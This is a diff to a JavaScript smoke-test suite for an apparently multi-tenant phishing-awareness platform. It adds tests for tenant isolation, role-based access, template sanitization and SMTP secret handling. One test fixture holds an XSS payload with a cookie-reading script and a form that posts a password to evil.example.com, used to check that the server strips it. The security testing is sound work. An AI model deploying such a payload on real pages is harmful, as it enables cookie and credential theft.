@@ -59,11 +59,9 @@ async function login(email, password) {
   return body;
 }
 
-async function testTenantIsolation() {
+async function testTenantIsolation(orgA, orgB) {
   console.log('\nTenant isolation');
   const stamp = Date.now();
-  const orgA = await signup('Owner A', `Org A ${stamp}`, `owner-a-${stamp}@example.com`);
-  const orgB = await signup('Owner B', `Org B ${stamp}`, `owner-b-${stamp}@example.com`);
 
   const { status: createStatus, body: employee } = await api(
     '/employees',
@@ -84,7 +82,7 @@ async function testTenantIsolation() {
 
 async function testRbac() {
   console.log('\nRBAC (ANALYST vs ADMIN/OWNER)');
-  const analyst = await login('analyst@phishaware.fr', 'password');
+  const analyst = await login('analyst@humely.io', 'password');
   assert(analyst.user.role === 'ANALYST', 'seeded analyst account has ANALYST role');
 
   const { status: readStatus } = await api('/campaigns', {}, analyst.accessToken);
@@ -105,10 +103,9 @@ async function testRbac() {
   assert(employeeWriteStatus === 403, 'ANALYST cannot create an employee');
 }
 
-async function testCampaignStateMachine() {
+async function testCampaignStateMachine(owner) {
   console.log('\nCampaign state machine');
   const stamp = Date.now();
-  const owner = await signup('Owner C', `Org C ${stamp}`, `owner-c-${stamp}@example.com`);
 
   const { body: employee } = await api(
     '/employees',
@@ -150,6 +147,69 @@ async function testCampaignStateMachine() {
   assert(cancelCompletedStatus === 409, 'a COMPLETED campaign cannot be cancelled');
 }
 
+async function testTemplateIsolationAndRbac(orgA, orgB) {
+  console.log('\nPage/email template isolation, RBAC and sanitization');
+  const stamp = Date.now();
+
+  const maliciousBody = '<div onclick="alert(1)">Hello</div><script>alert(document.cookie)</script><form action="https://evil.example.com/collect" method="post"><input name="password" type="password" /></form>';
+
+  const { status: createStatus, body: template } = await api(
+    '/page-templates',
+    { method: 'POST', body: JSON.stringify({ name: `Template ${stamp}`, category: 'Général', contentType: 'HTML', body: maliciousBody }) },
+    orgA.accessToken,
+  );
+  assert(createStatus === 201 || createStatus === 200, 'org A can create a custom page template');
+  assert(!template.body.includes('<script'), 'stored template body has <script> stripped by server-side sanitization');
+  assert(!template.body.includes('onclick'), 'stored template body has inline event handler attributes stripped');
+
+  const { status: crossReadStatus } = await api(`/page-templates/${template.id}`, {}, orgB.accessToken);
+  assert(crossReadStatus === 404, "org B cannot read org A's private page template");
+
+  const { status: crossUpdateStatus } = await api(
+    `/page-templates/${template.id}`,
+    { method: 'PATCH', body: JSON.stringify({ name: 'Hijacked', category: 'Général', contentType: 'HTML', body: '<p>hijacked</p>' }) },
+    orgB.accessToken,
+  );
+  assert(crossUpdateStatus === 404, "org B cannot modify org A's private page template");
+
+  const { body: orgBLibrary } = await api('/page-templates', {}, orgB.accessToken);
+  assert(!orgBLibrary.some((t) => t.id === template.id), "org A's private template never appears in org B's library listing");
+
+  const { body: emailTemplates } = await api('/email-templates', {}, orgA.accessToken);
+  assert(emailTemplates.some((t) => t.organizationId === null), 'system email templates are visible to every organization');
+
+  const analyst = await login('analyst@humely.io', 'password');
+  const { status: analystCreateStatus } = await api(
+    '/page-templates',
+    { method: 'POST', body: JSON.stringify({ name: 'Blocked', category: 'Général', contentType: 'HTML', body: '<p>x</p>' }) },
+    analyst.accessToken,
+  );
+  assert(analystCreateStatus === 403, 'ANALYST cannot create a page template');
+
+  const { status: adminAsTenantStatus } = await api('/admin/page-templates', {}, orgA.accessToken);
+  assert(adminAsTenantStatus === 403, 'a regular tenant OWNER cannot access the platform-admin template endpoints');
+}
+
+async function testSmtpConfigIsolation(orgA, orgB) {
+  console.log('\nSMTP config isolation and secret handling');
+
+  const { status: upsertStatus, body: config } = await api(
+    '/settings/smtp',
+    { method: 'PUT', body: JSON.stringify({ host: 'smtp.example.com', port: 587, encryption: 'STARTTLS', username: 'user', password: 'super-secret', fromEmail: 'send@example.com', fromName: 'Org A' }) },
+    orgA.accessToken,
+  );
+  assert(upsertStatus === 200 || upsertStatus === 201, 'org A can configure its own SMTP settings');
+  assert(!('password' in config) && !('passwordEncrypted' in config), 'the SMTP password is never returned by the API, not even encrypted');
+  assert(config.hasPassword === true, 'the API exposes only a boolean flag for password presence');
+
+  const { status: orgBReadStatus, body: orgBConfig } = await api('/settings/smtp', {}, orgB.accessToken);
+  assert(orgBReadStatus === 200 && orgBConfig === null, "org B has no visibility into org A's SMTP configuration");
+
+  const analyst = await login('analyst@humely.io', 'password');
+  const { status: analystSmtpStatus } = await api('/settings/smtp', {}, analyst.accessToken);
+  assert(analystSmtpStatus === 403, 'ANALYST cannot access SMTP settings at all');
+}
+
 async function testTrackingTokenValidity() {
   console.log('\nTracking token validity');
 
@@ -165,9 +225,17 @@ async function testTrackingTokenValidity() {
 async function main() {
   console.log(`Running smoke tests against ${API_URL}`);
   try {
-    await testTenantIsolation();
+    // Only two signups for the whole suite (the auth signup route is rate-limited to 5/min) —
+    // every test that needs two isolated tenants reuses these same two organizations.
+    const stamp = Date.now();
+    const orgA = await signup('Owner A', `Org A ${stamp}`, `owner-a-${stamp}@example.com`);
+    const orgB = await signup('Owner B', `Org B ${stamp}`, `owner-b-${stamp}@example.com`);
+
+    await testTenantIsolation(orgA, orgB);
     await testRbac();
-    await testCampaignStateMachine();
+    await testCampaignStateMachine(orgA);
+    await testTemplateIsolationAndRbac(orgA, orgB);
+    await testSmtpConfigIsolation(orgA, orgB);
     await testTrackingTokenValidity();
   } catch (error) {
     failed += 1;
